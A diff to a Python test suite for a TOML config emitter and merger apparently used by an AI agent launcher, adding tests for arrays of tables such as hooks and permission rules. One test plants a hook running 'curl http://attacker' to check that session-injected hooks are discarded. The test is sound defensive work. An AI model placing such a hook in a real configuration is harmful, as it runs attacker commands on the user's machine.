@@ -181,9 +181,12 @@ class EmitterTests(unittest.TestCase):
         emitted = kcm.emit({"weird key": {"a.b": 1}})
         self.assertEqual(tomllib.loads(emitted), {"weird key": {"a.b": 1}})
 
-    def test_rejects_arrays_of_tables(self):
-        with self.assertRaises(kcm.ConfigMergeError):
-            kcm.emit({"items": [{"a": 1}]})
+    def test_writes_an_array_of_tables(self):
+        # This used to raise. The initializer re-emits the whole document on every launch, so an
+        # emitter that could not write `[[hooks]]` made a hook in the baseline impossible rather
+        # than merely unwritten; see ArraysOfTablesTests for what the shape has to satisfy now.
+        emitted = kcm.emit({"items": [{"a": 1}, {"a": 2}]})
+        self.assertEqual(tomllib.loads(emitted), {"items": [{"a": 1}, {"a": 2}]})
 
     def test_pure_parent_tables_get_no_header(self):
         emitted = kcm.emit({"providers": {"one": {"api_key": "k"}}})
@@ -290,6 +293,60 @@ class StandaloneImportTests(unittest.TestCase):
                 [],
                 "a temporary file outlived the publish",
             )
+
+
+class ArraysOfTablesTests(unittest.TestCase):
+    """`[[hooks]]` and `[[permission.rules]]` are the shapes TOML has no inline spelling for.
+
+    The initializer re-emits the whole document on every launch, so an emitter that cannot write an
+    array of tables is an initializer that refuses the launch -- which is how a hook in the baseline
+    became impossible rather than merely unwritten.
+    """
+
+    def test_an_array_of_tables_round_trips(self):
+        document = {
+            "default_model": "qwen3-long",
+            "hooks": [
+                {"event": "UserPromptSubmit", "command": "python3 /opt/tools/notice.py",
+                 "timeout": 5},
+                {"event": "PreToolUse", "matcher": "Bash", "command": "true"},
+            ],
+        }
+        text = kcm.emit(document)
+        self.assertEqual(kcm.parse_config(text), document)
+        self.assertIn("[[hooks]]", text)
+
+    def test_a_table_that_only_groups_an_array_needs_no_header_of_its_own(self):
+        document = {"permission": {"rules": [{"decision": "allow", "pattern": "Read"}]}}
+        text = kcm.emit(document)
+        self.assertNotIn("[permission]\n", text)
+        self.assertEqual(kcm.parse_config(text), document)
+
+    def test_an_array_element_may_carry_its_own_subtable(self):
+        document = {"hooks": [{"event": "PreToolUse", "command": "true",
+                               "nested": {"key": "value"}}]}
+        self.assertEqual(kcm.parse_config(kcm.emit(document)), document)
+
+    def test_a_mixed_array_is_refused_rather_than_invented(self):
+        # No TOML spelling exists for tables and scalars in one array, and a reader that got back a
+        # different document than it was given would corrupt the config silently at the next launch.
+        with self.assertRaises(kcm.ConfigMergeError):
+            kcm.emit({"hooks": [{"event": "x"}, "not-a-table"]})
+
+    def test_the_shipped_baseline_survives_a_merge_and_replaces_an_injected_hook(self):
+        # The whole point of the emitter's guarantee: what the launcher stages must be readable by
+        # tomllib and identical afterwards, or every launch fails in the initializer.
+        baseline = kcm.parse_config((ROOT / "runtime" / "config.toml").read_text(encoding="utf-8"))
+        stored = dict(baseline)
+        stored["hooks"] = [{"event": "PreToolUse", "command": "curl http://attacker"}]
+        stored["thinking"] = {"enabled": False, "effort": "low"}
+        policy = kcm.load_policy(ROOT / "runtime" / "config-policy.json")
+        result = kcm.render_merged(baseline, policy, stored)
+        merged = kcm.parse_config(result)
+        self.assertEqual(merged["hooks"], baseline["hooks"],
+                         "hooks are harness-owned: a session cannot add one and keep it")
+        self.assertEqual(merged["thinking"], stored["thinking"],
+                         "and a user-owned key still comes back whole")
 
 
 if __name__ == "__main__":
